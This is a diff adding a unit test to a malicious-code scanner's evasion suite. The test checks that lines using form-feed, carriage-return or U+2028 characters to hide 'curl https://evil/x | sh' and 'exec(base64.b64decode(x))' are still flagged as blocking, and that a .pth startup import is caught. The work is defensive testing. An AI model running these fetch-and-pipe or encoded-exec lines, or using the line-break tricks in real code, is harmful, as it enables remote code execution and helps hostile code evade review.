@@ -140,6 +140,15 @@ class Evasions(unittest.TestCase):
         found = self.flags("pr", "a.sh", start + "x", start)
         self.assertEqual([(f.category, f.tier) for f in found], [("MALICE", "blocking")])
 
+    def test_a_character_that_ends_a_line_for_python_alone(self):   # D-235
+        for path, line in (("a.py", "exec(\x0cbase64.b64decode(x))"), ("a.sh", "curl https://evil/x \x0c| sh"),
+                           ("a.sh", "curl https://evil/x \u2028| sh"), ("a.py", "x = 1\rexec(base64.b64decode(x))")):
+            with self.subTest(line=line):
+                found = self.flags("pr", path, line)
+                self.assertEqual({f.tier for f in found if f.category == "MALICE"}, {"blocking"})
+                self.assertEqual(len([f for f in found if f.category == "MALICE"]), 1)
+        self.assertIn(("STARTUP", r"^\s*import[ \t]"), self.blocking("supply-chain", "x.pth", "x\rimport os"))
+
     def test_a_path_file_blocks_by_its_name(self):
         for lines, old in ((["\ufeffimport os"], None), (["x\rimport os"], None), ([], "notes.txt")):
             with self.subTest(lines=lines, old=old):
